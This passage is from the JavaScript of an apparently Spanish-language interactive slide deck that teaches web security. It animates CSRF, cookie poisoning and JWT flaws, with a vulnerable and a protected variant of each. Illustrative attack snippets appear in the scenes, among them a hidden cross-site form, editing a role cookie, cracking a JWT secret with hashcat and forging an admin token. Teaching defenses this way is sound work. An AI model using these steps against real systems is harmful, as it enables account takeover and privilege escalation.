+    st("s", "c", T("Pulsera con sello", "Sesión activa: SameSite=Lax"), "ok", T("Ana trae la pulsera, y el pedido válido lleva un código.", "Cookie SameSite=Lax y token CSRF por sesión."), T("Dos barreras: cookie y token.", "Set-Cookie: sid=5501; SameSite=Lax\ncsrf_token=k8m2…"), { g: "band", hold: { c: H("valid", "Pulsera + código", "sid + csrf_token") } }),
+    st("x", "c", T("Firma este pedido", "POST oculto a app.local"), "attack", T("Alguien intenta engañarla igual.", "El sitio trampa dispara el mismo formulario."), T("El intento ocurre igual.", "<form action=\"https://app.local/transferir\" method=\"POST\">")),
+    st("c", "s", T("Pedido sin pulsera", "POST sin cookie (SameSite)"), "defense", T("La pulsera solo se muestra en puertas de este evento.", "SameSite=Lax retiene la cookie en POST externo."), T("El pedido llega sin tu identidad.", "POST /transferir HTTP/1.1\n[Cookie omitida]"), { blocked: true, badge: "SameSite activo" }),
+    st("s", "c", T("Rechazado", "403 · falta token CSRF"), "defense", T("Sin el código secreto, la recepción no firma.", "El servidor exige un token que el atacante no conoce."), T("Segunda barrera: token anti-CSRF.", "HTTP/1.1 403 Forbidden"), { hold: { s: H("defense", "Pedido rechazado", "Token CSRF inválido") } })
+  ] }) };
+
+/* 14 · Cookie Poisoning */
+const XD = A("x", "attacker", "Intruso", "Atacante", "Edita su cookie", "DevTools");
+SCENES.s14 = { lab: "Editarás una cookie en DevTools y verás si el servidor la cree.", variants: V_AP,
+  build: ({ v }) => ({ actors: [XD, C, SV], steps: v === "vuln" ? [
+    st("s", "c", T("Boleto: VIP no", "Set-Cookie: role=user"), "attack", T("Te dan un boleto con tu categoría escrita a mano.", "El rol viaja en una cookie legible y sin firma."), T("La categoría vive en el boleto.", "Set-Cookie: user=ana; role=user"), { hold: { c: H("neutral", "Boleto: user", "role=user") } }),
+    st("x", "c", T("Escribo VIP", "Edita role=admin"), "attack", T("El intruso reescribe el boleto con marcador.", "Cambia la cookie desde las DevTools."), T("Cualquiera puede editar su cookie.", "document.cookie = 'role=admin'"), { hold: { c: H("attack", "Boleto: admin", "role=admin") } }),
+    st("c", "s", T("Boleto alterado", "Cookie: role=admin"), "attack", T("Muestra el boleto alterado en la puerta.", "El navegador envía la cookie manipulada."), T("La recepción lo lee tal cual.", "GET /admin HTTP/1.1\nCookie: user=ana; role=admin")),
+    st("s", "c", T("Panel admin", "200 OK · /admin"), "attack", T("El portero cree lo que dice el boleto.", "El servidor confió en el valor del cliente."), T("Ascenso a admin sin permiso.", "HTTP/1.1 200 OK"))
+  ] : [
+    st("s", "c", T("Boleto con número", "Set-Cookie: sid (rol en servidor)"), "ok", T("Te dan un boleto con solo un número; la lista queda adentro.", "La cookie es un ID opaco; el rol vive en el servidor."), T("Tu categoría está en la lista del portero.", "Set-Cookie: sid=9f8a7c; HttpOnly; Secure"), { g: "band", hold: { c: H("valid", "Boleto nº 9f8a", "sid=9f8a7c"), s: H("defense", "Lista: 9f8a → user", "Redis: 9f8a → user") } }),
+    st("x", "c", T("Escribo VIP", "Edita la cookie"), "attack", T("El intruso intenta escribir otro número.", "Cambia el valor de la cookie."), T("Puede editar su copia, no la lista.", "document.cookie = 'sid=admin'")),
+    st("c", "s", T("Boleto inventado", "sid=admin no existe"), "defense", T("El portero busca el número y no lo encuentra.", "El servidor no halla la sesión (o falla el HMAC)."), T("Lo que dice el cliente no cuenta.", "GET /admin HTTP/1.1\nCookie: sid=admin"), { blocked: true, badge: "Estado en servidor" }),
+    st("s", "c", T("Rechazado", "403 Forbidden"), "defense", T("La recepción solo cree en su lista.", "El estado autoritativo se queda en el servidor."), T("Poisoning mitigado.", "HTTP/1.1 403 Forbidden"))
+  ] }) };
+
+/* 15 · Fallas JWT */
+SCENES.s15 = { lab: "Enviarás tokens manipulados y observarás qué validaciones los frenan.", variants: V_AP,
+  controls: [{ id: "fl", type: "select", label: "Falla", def: "none", options: [["none", "alg: none"], ["weak", "Secreto débil"], ["exp", "Sin exp"]] }],
+  build: ({ v, o }) => {
+    const vuln = v === "vuln", f = o.fl;
+    const Xs = A("x", "attacker", "Intruso", "Atacante", "Fabrica pases", "forja tokens");
+    const Ss = A("s", "server", "Guardia", "Servidor", "Valida el pase", "API protegida");
+    const D = {
+      none: vuln ? [hl(["x"], "attack", T("El intruso borra el sello de su pase falso.", "Cambia alg a none y elimina la firma."), T("Pase sin sello.", "{\"alg\":\"none\"}"), { hold: { x: H("attack", "Pase sin sello", "alg: none · sin firma") } }),
+        st("x", "s", T("Pase sin sello", "Token sin firma"), "attack", T("Se lo muestra a un guardia que no revisa sellos.", "El servidor lo recibe sin validar el algoritmo."), T("Nadie exigió sello.", "Authorization: Bearer eyJ…."), { g: "seal" }),
+        st("s", "x", T("Pasa, admin", "200 OK · admin"), "attack", T("El guardia lo deja pasar como administrador.", "La librería acepta alg: none."), T("Falla crítica.", "verify(token) → OK sin firma"))]
+        : [hl(["x"], "attack", T("El intruso borra el sello de su pase falso.", "Cambia alg a none y elimina la firma."), T("Pase sin sello.", "{\"alg\":\"none\"}"), { hold: { x: H("attack", "Pase sin sello", "alg: none · sin firma") } }),
+        st("x", "s", T("Pase sin sello", "Token sin firma"), "defense", T("El guardia exige sello de la oficina.", "El servidor solo permite el algoritmo esperado."), T("Lista blanca de algoritmos.", "verify(token, algorithms=['RS256'])"), { blocked: true, badge: "Whitelist de alg" }),
+        st("s", "x", T("Rechazado", "401 Unauthorized"), "defense", T("No pasa sin sello válido.", "alg: none rechazado."), T("Ignora el alg del cliente.", "HTTP/1.1 401 Unauthorized"))],
+      weak: vuln ? [hl(["x"], "attack", T("El intruso adivina la tinta del sello en su casa.", "Prueba secretos de diccionario offline."), T("Sin límite de intentos.", "hashcat -m 16500 token.txt wordlist"), { hold: { x: H("attack", "Descubrió 'secreto123'", "secreto = secreto123") } }),
+        st("x", "s", T("Sello propio válido", "Token firmado con su clave"), "attack", T("Fabrica pases con sello perfecto.", "Firma un token admin con el secreto hallado."), T("La firma sí coincide.", "sign({role:'admin'}, 'secreto123')"), { g: "seal" }),
+        st("s", "x", T("Pasa, admin", "200 OK · admin"), "attack", T("El guardia confía en el sello.", "La firma es válida: se acepta."), T("Un secreto débil lo rompe todo.", "verify() ✓"))]
+        : [hl(["x"], "defense", T("La tinta es imposible de adivinar.", "Secreto aleatorio de 256 bits: inviable por fuerza bruta."), T("Alta entropía o llaves asimétricas.", "secret = 32 bytes aleatorios"), { hold: { x: H("defense", "Fuerza bruta inviable", "Secreto 256 bits") } }),
+        st("x", "s", T("Sello inventado", "Firma con clave errada"), "defense", T("Su sello no coincide con el de la oficina.", "La firma no coincide con el secreto real."), T("Verificación estricta.", "verify() ✗"), { blocked: true, badge: "Secreto fuerte" }),
+        st("s", "x", T("Rechazado", "401 Unauthorized"), "defense", T("No pasa.", "Token rechazado."), T("Firma inválida.", "HTTP/1.1 401 Unauthorized"))],
+      exp: vuln ? [hl(["x"], "attack", T("El intruso guarda un pase robado que nunca vence.", "Posee un token robado sin campo exp."), T("Sin fecha de caducidad.", "{\"sub\":\"ana\",\"role\":\"user\"}"), { hold: { x: H("attack", "Pase robado sin fecha", "Token sin exp") } }),
+        st("x", "s", T("Pase tras cerrar sesión", "Token tras el logout"), "attack", T("Lo usa meses después de que Ana se fue.", "Lo envía después de que la víctima cerró sesión."), T("El logout no lo anula.", "GET /perfil HTTP/1.1\nAuthorization: Bearer eyJ…"), { g: "seal" }),
+        st("s", "x", T("Pasa", "200 OK"), "attack", T("El pase aún luce válido.", "La firma sigue siendo válida."), T("Acceso indefinido.", "HTTP/1.1 200 OK"))]
+        : [hl(["x"], "defense", T("El pase robado vence en minutos.", "El token trae exp de 10 minutos."), T("Ventana corta.", "{\"exp\": +10 min}"), { hold: { x: H("defense", "Pase vence en 10 min", "exp corto") } }),
+        st("x", "s", T("Pase vencido", "Token expirado"), "defense", T("El guardia mira la fecha y lo rechaza.", "El servidor valida exp en cada llamada."), T("Validar exp, iss y aud.", "verify(): exp < now → error"), { blocked: true, badge: "exp validado" }),
+        st("s", "x", T("Rechazado", "401 Unauthorized"), "defense", T("Hay que pedir un pase nuevo.", "Se exige refresh o nuevo login."), T("Rotación de refresh tokens.", "HTTP/1.1 401 Unauthorized"))]
+    };
+    return { actors: [Xs, Ss], steps: D[f] };
+  } };
+
+/* ---------- Render de escena SVG ---------- */
+const ROLE = { client: { c: "#2563EB", f: "#EFF6FF", i: "#1D4ED8" }, server: { c: "#047857", f: "#ECFDF5", i: "#065F46" }, attacker: { c: "#F0605D", f: "#FFF1F0", i: "#B42318" } };
+const STC = { ok: ["#0D9488", "#CCFBF1", "#0F766E"], attack: ["#F0605D", "#FEE2E2", "#B42318"], defense: ["#0EA5A4", "#CFFAFE", "#0E7490"] };
+const HOLD = { valid: ["#CCFBF1", "#0D9488", "#0F766E"], attack: ["#FEE2E2", "#F0605D", "#B42318"], defense: ["#CFFAFE", "#0EA5A4", "#0E7490"], neutral: ["#F1F5F9", "#CBD5E1", "#334155"] };
+const W = 960, Hh = 214;
+
+function icon(role, mode, x, y) {
+  const c = ROLE[role].c;
+  if (mode === "a") {
+    if (role === "server") return `<g transform="translate(${x},${y})" fill="none" stroke="${c}" stroke-width="2.2"><rect x="3" y="10" width="26" height="16" rx="2"/><path d="M1 10h30M10 26v-8h6v8"/><circle cx="22" cy="19" r="1.6" fill="${c}"/></g>`;
+    return `<g transform="translate(${x},${y})" fill="none" stroke="${c}" stroke-width="2.2"><circle cx="16" cy="9" r="5"/><path d="M5 27c0-7 5-10 11-10s11 3 11 10"/>${role === "client" ? `<circle cx="9" cy="22" r="3" stroke="${ROLE.client.c}"/>` : ""}</g>`;
+  }
+  if (role === "client") return `<g transform="translate(${x},${y})" fill="none" stroke="${c}" stroke-width="2.2"><rect x="2" y="5" width="28" height="20" rx="3"/><path d="M2 11h28"/><circle cx="6" cy="8" r="1" fill="${c}"/></g>`;
+  if (role === "server") return `<g transform="translate(${x},${y})" fill="none" stroke="${c}" stroke-width="2.2"><rect x="3" y="3" width="26" height="8" rx="2"/><rect x="3" y="13" width="26" height="8" rx="2"/><circle cx="8" cy="7" r="1.2" fill="${c}"/><circle cx="8" cy="17" r="1.2" fill="${c}"/><path d="M16 21v5M8 27h16"/></g>`;
+  return `<g transform="translate(${x},${y})" fill="none" stroke="${c}" stroke-width="2.2" stroke-linejoin="round"><path d="M16 4L29 27H3z"/><path d="M16 12v8"/><circle cx="16" cy="23" r="0.8" fill="${c}"/></g>`;
+}
+
+function renderScene(p, anim) {
+  const sc = p.actors, S = p.steps, i = p.i, s = S[i], m = p.mode, n = sc.length;
+  const aw = n === 2 ? 270 : 236, cs = n === 2 ? [200, 760] : [130, 480, 830];
+  const cx = {}; sc.forEach((a, k) => cx[a.id] = cs[k]);
+  const hold = {};
+  for (let k = 0; k <= i; k++) if (S[k].hold) for (const id in S[k].hold) { if (S[k].hold[id] === null) delete hold[id]; else hold[id] = S[k].hold[id]; }
+  const inv = new Set([s.from, s.to, ...(s.hl || [])].filter(Boolean));
+  const ay = 8, ah = 100, lane = 160;
+  let g = "<defs>";
+  sc.forEach(a => {
+    const x = cx[a.id] - aw / 2;
+    g += `<clipPath id="cl-${p.id}-${a.id}"><rect x="${x}" y="${ay}" width="${aw}" height="${ah}" rx="12"/></clipPath>`;
+  });
+  g += "</defs>";
+  sc.forEach(a => {
+    const x = cx[a.id] - aw / 2, r = ROLE[a.role], on = inv.size === 0 || inv.has(a.id);
+    const nm = fit(a.name[m], aw - 70, 17, 13, 800, SANS), sb = fit(a.sub[m], aw - 32, 13, 11, 500, SANS);
+    g += `<g opacity="${on ? 1 : 0.36}"><rect x="${x}" y="${ay}" width="${aw}" height="${ah}" rx="12" fill="${on ? "#fff" : r.f}" stroke="${r.c}" stroke-width="${inv.has(a.id) ? 3 : 2}"/>
+      <g clip-path="url(#cl-${p.id}-${a.id})"><rect x="${x}" y="${ay}" width="${aw}" height="6" fill="${r.c}"/></g>${icon(a.role, m, x + aw - 46, ay + 14)}
+      <text data-box="${x},${ay},${aw},${ah}" x="${x + 16}" y="${ay + 34}" font-size="${nm.s}" font-weight="800" fill="${r.i}" font-family="${SANS}">${esc(nm.t)}</text>
+      <text data-box="${x},${ay},${aw},${ah}" x="${x + 16}" y="${ay + 53}" font-size="${sb.s}" fill="#4B5563" font-family="${SANS}">${esc(sb.t)}</text>`;
+    const h = hold[a.id];
+    if (h) {
+      const hc = HOLD[h[0]], txt = h[1][m], fo = m === "a" ? SANS : MONO, fw = m === "a" ? 700 : 600;
+      const f = fit(txt, aw - 52, 13, 10, fw, fo), w = Math.min(aw - 32, tw(f.t, f.s, fw, fo) + 24);
+      g += `<rect x="${x + 16}" y="${ay + 64}" width="${w}" height="26" rx="13" fill="${hc[0]}" stroke="${hc[1]}" stroke-width="1.5"/>
+      <text data-box="${x + 16},${ay + 64},${w},26" x="${x + 16 + w / 2}" y="${ay + 82}" text-anchor="middle" font-size="${f.s}" font-weight="${fw}" fill="${hc[2]}" font-family="${fo}">${esc(f.t)}</text>`;
+    }
+    g += "</g>";
+  });
+  let late = "", path = "", pk = "";
+  if (s.from && s.to) {
+    const x1 = cx[s.from], x2 = cx[s.to], dir = x2 > x1 ? 1 : -1, span = Math.abs(x2 - x1);
+    const fr = ROLE[sc.find(a => a.id === s.from).role];
+    const col = STC[s.state] || [fr.c, fr.f, fr.i];
+    const blocked = !!s.blocked, bx = x2 - dir * 80, endX = blocked ? bx - dir * 22 : x2;
+    const ybot = ay + ah;
+    const d = blocked ? `M${x1} ${ybot} V${lane} H${endX}` : `M${x1} ${ybot} V${lane} H${x2} V${ybot + 12}`;
+    path = `<path id="arrow" d="${d}" fill="none" stroke="${col[0]}" stroke-width="3.5" stroke-linejoin="round" stroke-linecap="round"/>`;
+    const lbl = s.msg[m], fo = m === "a" ? SANS : MONO, fw = m === "a" ? 700 : 600;
+    const lim = (blocked ? Math.abs(bx - x1) : span) - 30;
+    const f = fit(lbl, Math.min(lim, 330) - 26, 14, 11, fw, fo), pw = tw(f.t, f.s, fw, fo) + 26;
+    const mid = (x1 + (blocked ? endX : x2)) / 2, py = lane - 36;
+    late += `<g class="late"><rect x="${mid - pw / 2}" y="${py}" width="${pw}" height="26" rx="13" fill="${col[1]}" stroke="${col[0]}" stroke-width="1.5"/>
+      <text data-box="${mid - pw / 2},${py},${pw},26" x="${mid}" y="${py + 18}" text-anchor="middle" font-size="${f.s}" font-weight="${fw}" fill="${col[2]}" font-family="${fo}">${esc(f.t)}</text></g>`;
+    if (!blocked) late += `<polygon class="late" points="${x2},${ybot + 1} ${x2 - 8},${ybot + 14} ${x2 + 8},${ybot + 14}" fill="${col[0]}"/>`;
+    else {
+      late += `<line class="late" x1="${bx + dir * 22}" y1="${lane}" x2="${x2}" y2="${lane}" stroke="#CBD5E1" stroke-width="2.5" stroke-dasharray="3 7"/>
+      <path class="late" d="M${bx} ${lane - 21} l18 7 v15 q0 13 -18 21 q-18 -8 -18 -21 v-15z" fill="#0EA5A4"/>
+      <text class="late" x="${bx}" y="${lane + 6}" text-anchor="middle" font-size="18" font-weight="900" fill="#fff" font-family="${SANS}">✕</text>`;
+      const bt = s.badge || "Defensa activa", f2 = fit(bt, 190, 13, 11, 800, SANS), bw = tw(f2.t, f2.s, 800, SANS) + 30, by = lane + 20;
+      late += `<g class="late"><rect x="${bx - bw / 2}" y="${by}" width="${bw}" height="26" rx="13" fill="#CFFAFE" stroke="#0EA5A4" stroke-width="1.5"/>
+      <path d="M${bx - bw / 2 + 11} ${by + 6} l7 2.6 v5 q0 5 -7 7.4 q-7 -2.4 -7 -7.4 v-5z" fill="#0EA5A4"/>
+      <text data-box="${bx - bw / 2},${by},${bw},26" x="${bx + 7}" y="${by + 18}" text-anchor="middle" font-size="${f2.s}" font-weight="800" fill="#0E7490" font-family="${SANS}">${esc(f2.t)}</text></g>`;
+    }
+    const mk = m === "a" ? (s.g === "band" ? `<circle r="5" fill="none" stroke="#fff" stroke-width="2.5"/>` : s.g === "seal" ? `<path d="M-5 0l3.5 3.5 7-7" fill="none" stroke="#fff" stroke-width="2.5" stroke-linecap="round"/>` : `<circle r="3" fill="#fff"/>`) : `<circle r="3" fill="#fff"/>`;
+    pk = `<g id="pk"><circle r="11" fill="${col[0]}"/>${mk}</g>`;
+  }
+  p.stage.innerHTML = `<svg viewBox="0 0 ${W} ${Hh}" role="img" aria-label="Diagrama paso ${i + 1}">${g}${path}${late}${pk}</svg>`;
+  const svg = p.stage.firstChild, a = svg.querySelector("#arrow"), k = svg.querySelector("#pk");
+  cancelAnimationFrame(p.raf);
+  if (a && k) {
+    const L = a.getTotalLength();
+    const put = t => { const q = a.getPointAtLength(L * t); k.setAttribute("transform", `translate(${q.x},${q.y})`); k.style.opacity = t >= 0.99 ? 0 : 1; a.style.strokeDasharray = L; a.style.strokeDashoffset = L * (1 - t); };
+    if (anim && !reduced) {
+      const dur = Math.max(650, L * 1.7), t0 = performance.now();
+      const tick = now => { let t = Math.min(1, (now - t0) / dur); const e = t < .5 ? 2 * t * t : 1 - Math.pow(-2 * t + 2, 2) / 2; put(e); if (t < 1) p.raf = requestAnimationFrame(tick); };
+      put(0); p.raf = requestAnimationFrame(tick);
+    } else { put(1); svg.querySelectorAll(".late").forEach(e => { e.style.animation = "none"; }); }
+  }
+}
+
+/* ---------- Reproductor ---------- */
+const players = [];
+const STL = { ok: "OK · VÁLIDO", attack: "RIESGO", defense: "DEFENSA ACTIVA", neutral: "PASO" };
+class Player {
+  constructor(root, id, cfg) {
+    this.root = root; this.id = id; this.cfg = cfg; this.mode = cfg.noMode ? "t" : "a";
+    this.variant = cfg.variants ? cfg.variants[0].k : null; this.opts = {}; (cfg.controls || []).forEach(c => this.opts[c.id] = c.def);
+    this.i = 0; this.playing = false; this.timer = null; this.raf = 0; this.mount(); this.rebuild(false);
+  }
+  mount() {
+    const c = this.cfg, r = this.root;
+    r.innerHTML = `<div class="fig-top">
+      <div class="fig-top-left">
+        ${c.noMode ? "" : `<div class="seg mode" data-r="mode" title="Analogía ↔ Técnico"><button type="button" data-m="a">Analogía</button><button type="button" data-m="t">Técnico</button></div>`}
+        ${c.variants ? `<div class="seg" data-r="var">${c.variants.map(v => `<button type="button" class="${v.cls}" data-v="${v.k}">${v.l}</button>`).join("")}</div>` : ""}
+      </div>
+      <div class="opts" data-r="opts"></div></div>
+      <div class="fig-stage"></div>
+      <div class="fig-info"><div class="banner"></div><div class="codecard"></div></div>
+      <div class="fig-ctl"><div class="btns">
+        <button type="button" data-a="reset">↺ Reiniciar</button><button type="button" data-a="prev">◀ Anterior</button>
+        <button type="button" class="primary" data-a="play">▶ Reproducir</button><button type="button" data-a="next">Siguiente ▶</button></div>
+        <div class="prog"><span class="stepnum"></span><div class="bar"><i></i></div></div></div>
+      ${c.lab ? `<div class="lab"><b>En el lab verás:</b><span>${esc(c.lab)}</span></div>` : ""}`;
+    this.stage = r.querySelector(".fig-stage");
+    const oc = r.querySelector('[data-r="opts"]');
+    (c.controls || []).forEach(ct => {
+      if (ct.type === "toggle") { const b = document.createElement("button"); b.type = "button"; b.className = "tog"; b.dataset.id = ct.id; oc.appendChild(b); }
+      else { const l = document.createElement("label"); l.innerHTML = `${ct.label}<select data-id="${ct.id}">${ct.options.map(o => `<option value="${o[0]}">${o[1]}</option>`).join("")}</select>`; l.querySelector("select").value = ct.def; oc.appendChild(l); }
+    });
+    r.addEventListener("click", e => {
+      const b = e.target.closest("button"); if (!b) return; b.blur();
+      if (b.dataset.m) { this.mode = b.dataset.m; this.draw(false); }
+      else if (b.dataset.v) { this.variant = b.dataset.v; this.pause(); this.i = 0; this.rebuild(true); }
+      else if (b.dataset.a) this.act(b.dataset.a);
+      else if (b.classList.contains("tog")) { this.opts[b.dataset.id] = !this.opts[b.dataset.id]; this.pause(); this.i = 0; this.rebuild(true); }
+    });
+    r.addEventListener("change", e => { const s = e.target.closest("select"); if (s) { this.opts[s.dataset.id] = s.value; this.pause(); this.i = 0; this.rebuild(true); } });
+    if (c.init) c.init(this);
+  }
+  act(a) { if (a === "reset") this.reset(); else if (a === "prev") { this.pause(); this.go(this.i - 1); } else if (a === "next") { this.pause(); this.go(this.i + 1); } else if (a === "play") this.toggle(); }
+  rebuild(anim) { const b = this.cfg.build({ v: this.variant, o: this.opts }); this.actors = b.actors; this.steps = b.steps; this.draw(anim); }
+  go(n) { n = Math.max(0, Math.min(this.steps.length - 1, n)); if (n === this.i) return false; this.i = n; this.draw(true); return true; }
+  reset() { this.pause(); this.i = 0; this.draw(true); }
+  toggle() { if (this.playing) return this.pause(); if (this.i >= this.steps.length - 1) { this.i = 0; this.draw(true); } this.playing = true; this.upBtn(); this.timer = setInterval(() => { if (!this.go(this.i + 1)) this.pause(); }, 2600); }
+  pause() { this.playing = false; clearInterval(this.timer); this.upBtn(); }
+  upBtn() { const b = this.root.querySelector('[data-a="play"]'); if (b) b.textContent = this.playing ? "⏸ Pausa" : "▶ Reproducir"; }
+  draw(anim) {
+    const c = this.cfg, r = this.root, s = this.steps[this.i], n = this.steps.length;
+    r.querySelectorAll("[data-m]").forEach(b => b.classList.toggle("on", b.dataset.m === this.mode));
+    r.querySelectorAll("[data-v]").forEach(b => b.classList.toggle("on", b.dataset.v === this.variant));
+    (c.controls || []).forEach(ct => { if (ct.type === "toggle") { const b = r.querySelector(`.tog[data-id="${ct.id}"]`); b.setAttribute("aria-pressed", !!this.opts[ct.id]); b.textContent = `${ct.label}: ${this.opts[ct.id] ? "ON" : "OFF"}`; } });
+    if (c.render) c.render(this); else renderScene(this, anim);
+    const ban = r.querySelector(".banner"), cc = r.querySelector(".codecard"), info = r.querySelector(".fig-info");
+    const stt = s.state || "neutral";
+    ban.className = "banner " + stt;
+    const sh = stt === "defense" ? '<svg width="11" height="11" viewBox="0 0 14 14"><path d="M7 1l5 2v4c0 3-2 5-5 6-3-1-5-3-5-6V3z" fill="#fff"/></svg>' : "";
+    ban.innerHTML = `<span class="chip">${sh}${STL[stt]}</span><span class="note"><b>Paso ${this.i + 1}/${n}:</b>${esc(s.note[this.mode])}</span>`;
+    const card = s.card;
+    info.classList.toggle("solo", !card);
+    cc.style.display = card ? "" : "none";
+    if (card) cc.innerHTML = this.mode === "t" ? `<div class="tag">HTTP real</div><pre>${esc(card.t)}</pre>` : `<div class="tag">En la vida real</div><p>${esc(card.a)}</p>`;
+    r.querySelector(".stepnum").textContent = `Paso ${this.i + 1} de ${n}`;
+    r.querySelector(".bar i").style.width = `${((this.i + 1) / n) * 100}%`;
+    r.querySelector('[data-a="prev"]').disabled = this.i === 0;
+    r.querySelector('[data-a="next"]').disabled = this.i === n - 1;
+    this.upBtn();
+  }
+}
+
+/* ---------- Presentación ---------- */
+const slides = [...document.querySelectorAll(".slide")];
+let cur = 0;
+slides.forEach((sl, k) => {
+  const id = sl.dataset.scene; if (!id) return;
+  players[k] = new Player(sl.querySelector("[data-fig]"), id, SCENES[id]);
+});
+function show(k) {
+  if (players[cur]) players[cur].pause();
+  cur = Math.max(0, Math.min(slides.length - 1, k));
+  slides.forEach((s, j) => s.classList.toggle("active", j === cur));
+  const s = slides[cur];
+  document.getElementById("h-n").textContent = `${String(cur + 1).padStart(2, "0")} / ${slides.length}`;
+  document.getElementById("h-spk").textContent = s.dataset.spk;
+  document.getElementById("h-time").textContent = s.dataset.time;
+  document.getElementById("prog").style.width = `${((cur + 1) / slides.length) * 100}%`;
+  document.getElementById("b-prev").disabled = cur === 0;
+  document.getElementById("b-next").disabled = cur === slides.length - 1;
+  if (players[cur]) players[cur].draw(false);
+  document.querySelectorAll(".iitem").forEach((e, j) => e.classList.toggle("on", j === cur));
+  document.getElementById("stage").scrollTop = 0;
+}
+document.getElementById("b-prev").onclick = e => { e.currentTarget.blur(); show(cur - 1); };
+document.getElementById("b-next").onclick = e => { e.currentTarget.blur(); show(cur + 1); };
+document.querySelectorAll("[data-jump]").forEach(b => b.addEventListener("click", () => show(Number(b.dataset.jump))));
+const ig = document.getElementById("igrid");
+const dr = document.getElementById("drawer");
+slides.forEach((s, k) => { const b = document.createElement("button"); b.type = "button"; b.className = "iitem"; b.innerHTML = `<small>Slide ${k + 1} · ${s.dataset.spk} · ${s.dataset.time.split("·")[1].trim()}</small><strong>${s.dataset.title}</strong>`; b.onclick = () => { dr.classList.remove("open"); show(k); }; ig.appendChild(b); });
+document.getElementById("b-index").onclick = () => dr.classList.add("open");
+document.getElementById("b-close").onclick = () => dr.classList.remove("open");
+dr.onclick = e => { if (e.target === dr) dr.classList.remove("open"); };
+
+document.addEventListener("keydown", e => {
+  if (/INPUT|SELECT|TEXTAREA/.test(e.target.tagName)) return;
+  const p = players[cur];
+  if (e.key === "ArrowRight") { e.preventDefault(); if (p && p.i < p.steps.length - 1) { p.pause(); p.go(p.i + 1); } else show(cur + 1); }
+  else if (e.key === "ArrowLeft") { e.preventDefault(); if (p && p.i > 0) { p.pause(); p.go(p.i - 1); } else show(cur - 1); }
+  else if (e.key === " ") { e.preventDefault(); if (p) p.toggle(); else show(cur + 1); }
+  else if (e.key === "r" || e.key === "R") { if (p) p.reset(); }
+  else if (e.key === "PageDown") { e.preventDefault(); show(cur + 1); }
+  else if (e.key === "PageUp") { e.preventDefault(); show(cur - 1); }
+  else if (e.key === "Home") show(0); else if (e.key === "End") show(slides.length - 1);
+  else if (e.key === "Escape") dr.classList.remove("open");
+});
+
+/* Reloj */
+let sec = 0, ck = null;
+const clk = document.getElementById("clock"), ct = document.getElementById("clk-t");
+const fm = n => `${String(Math.floor(n / 60)).padStart(2, "0")}:${String(n % 60).padStart(2, "0")}`;
+ct.onclick = () => { if (ck) { clearInterval(ck); ck = null; ct.textContent = "Reanudar"; } else { ck = setInterval(() => { sec++; clk.textContent = fm(sec); }, 1000); ct.textContent = "Pausar reloj"; } };
+document.getElementById("clk-r").onclick = () => { clearInterval(ck); ck = null; sec = 0; clk.textContent = "00:00"; ct.textContent = "Iniciar reloj"; };
+
+/* Hash para pruebas: #s=4&i=2&v=prot&m=t */
+const hp = new URLSearchParams(location.hash.slice(1));
+show((+hp.get("s") || 1) - 1);
+if (hp.get("s") && players[cur]) { const p = players[cur]; if (hp.get("m")) p.mode = hp.get("m"); if (hp.get("v")) { p.variant = hp.get("v"); p.rebuild(false); } p.i = Math.max(0, (+hp.get("i") || 1) - 1); p.draw(false); }
+
+/* Auditoría de layout (solo pruebas) */
+window.__audit = async function () {
+  const out = [], stage = document.getElementById("stage");
+  for (let k = 0; k < slides.length; k++) {
+    show(k); const p = players[k];
+    if (stage.scrollHeight > stage.clientHeight + 2) out.push(`slide ${k + 1}: scroll vertical ${stage.scrollHeight}>${stage.clientHeight}`);
+    if (!p) continue;
+    const vs = p.cfg.variants ? p.cfg.variants.map(v => v.k) : [null];
+    const ctls = p.cfg.controls ? p.cfg.controls.filter(c => c.type === "select").flatMap(c => c.options.map(o => [c.id, o[0]])) : [[null, null]];
+    for (const v of vs) for (const [cid, cv2] of ctls) for (const m of ["a", "t"]) {
+      p.variant = v; p.mode = m; if (cid) p.opts[cid] = cv2; p.rebuild(false);
+      for (let i = 0; i < p.steps.length; i++) {
+        p.i = i; p.draw(false); await new Promise(r => setTimeout(r, 0));
+        const tag = `slide ${k + 1} v=${v} ${cid || ""}=${cv2 || ""} m=${m} paso=${i + 1}`;
+        const svg = p.stage.querySelector("svg");
+        if (svg) {
+          const ts = [...svg.querySelectorAll("text")], bb = ts.map(t => t.getBBox());
+          ts.forEach((t, j) => {
+            const b = bb[j];
+            if (b.x < 0 || b.y < 0 || b.x + b.width > W || b.y + b.height > Hh) out.push(`${tag}: texto fuera del lienzo "${t.textContent}"`);
+            const bx = t.dataset.box; if (bx) { const [x, y, w, h] = bx.split(",").map(Number); if (b.x < x + 1 || b.x + b.width > x + w - 1 || b.y < y || b.y + b.height > y + h) out.push(`${tag}: texto desborda su caja "${t.textContent}" (${Math.round(b.width)} vs ${w})`); }
+          });
+          for (let a = 0; a < ts.length; a++) for (let b2 = a + 1; b2 < ts.length; b2++) { const A1 = bb[a], B1 = bb[b2]; const ox = Math.min(A1.x + A1.width, B1.x + B1.width) - Math.max(A1.x, B1.x), oy = Math.min(A1.y + A1.height, B1.y + B1.height) - Math.max(A1.y, B1.y); if (ox > 2 && oy > 3) out.push(`${tag}: textos encimados "${ts[a].textContent}" / "${ts[b2].textContent}"`); }
+        }
+        p.root.querySelectorAll(".banner,.codecard,.jwt-bar,.jpane").forEach(e => { if (e.scrollWidth > e.clientWidth + 2) out.push(`${tag}: desborde horizontal en ${e.className}`); });
+      }
+    }
+  }
+  show(0);
+  const pre = document.createElement("pre"); pre.id = "audit-out"; pre.textContent = out.length ? out.join("\n") : "AUDIT_OK"; document.body.appendChild(pre);
+  return out;
+};
+if (location.hash.includes("audit")) window.addEventListener("load", () => window.__audit());
+})();
+</script>
+</body>
+</html>
